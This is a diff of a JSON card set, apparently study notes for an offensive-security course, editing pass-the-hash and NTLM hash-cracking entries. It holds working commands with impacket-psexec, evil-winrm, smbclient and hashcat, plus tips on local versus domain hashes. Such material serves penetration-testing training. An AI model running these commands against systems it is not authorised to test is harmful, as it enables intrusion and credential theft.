@@ -21749,14 +21749,14 @@
   "id": "v3-ad-6",
   "phase": "AD Set: 6 Spray & Paths",
   "title": "Pass-the-hash & hash cracking",
-  "description": "NTLM hashes don't need cracking — pass them directly. If you do crack, use hashcat with rules.",
+  "description": "NTLM hashes don't need cracking — pass them directly. If you do crack, use hashcat with rules. Match the target to the hash: a LOCAL account hash only works on its own box with --local-auth (passing it to the DC fails); a domain hash goes to domain targets.",
   "commands": [
    {
-    "cmd": "impacket-psexec -hashes 00000000000000000000000000000000:'<NTHASH>' Administrator@$IP",
+    "cmd": "impacket-psexec -hashes 00000000000000000000000000000000:'<NTHASH>' '<USER>'@$IP",
     "explanation": "The course form, with the LM half written out as zeros. A bare colon works too; both mean an empty LM half"
    },
    {
-    "cmd": "evil-winrm -i $IP -u user -H '<NTLM_HASH>'",
+    "cmd": "evil-winrm -i $IP -u '<USER>' -H '<NTHASH>'",
     "explanation": "WinRM shell with the hash, in the user's own context rather than SYSTEM",
     "note": "Needs 5985 open and the account in Remote Management Users or the local Administrators group."
    },
@@ -21765,7 +21765,7 @@
     "explanation": "For a DOMAIN account hash. Using this form with a local account fails as though the hash were wrong, which is the usual confusion on this card"
    },
    {
-    "cmd": "hashcat -m 1000 hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule",
+    "cmd": "hashcat -m 1000 ~/loot/hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule",
     "explanation": "Crack the NT hash instead of passing it",
     "note": "A different workflow. Mode 1000 is NTLM. You do not need the plaintext to authenticate - crack only when you need the password itself, for a web login, a service, or reuse outside the domain."
    }
@@ -21851,7 +21851,7 @@
     "explanation": "SYSTEM shell with the hash. With a hash-type credential active the engine rewrites this to -hashes :NT automatically"
    },
    {
-    "cmd": "smbclient \\\\\\\\\\\\\\\\$IP\\\\\\\\<SHARE> -U Administrator --pw-nt-hash '<NTHASH>'",
+    "cmd": "smbclient \\\\\\\\\\\\\\\\$IP\\\\\\\\<SHARE> -U '<USER>' --pw-nt-hash '<NTHASH>'",
     "explanation": "smbclient takes the hash directly - no cracking, no impacket, when all you want is the share"
    }
   ],
@@ -25614,7 +25614,7 @@
     "explanation": "NTLM (mode 1000) — what you get out of the SAM or impacket-secretsdump. Straight rockyou pass"
    },
    {
-    "cmd": "hashcat -m 1000 hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule",
+    "cmd": "hashcat -m 1000 ~/loot/hashes.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule",
     "explanation": "Same NTLM hash with a rule file. best66 mutates every candidate, so it costs ~66x the time but catches Password1!, Summer2024 and friends"
    }
   ],
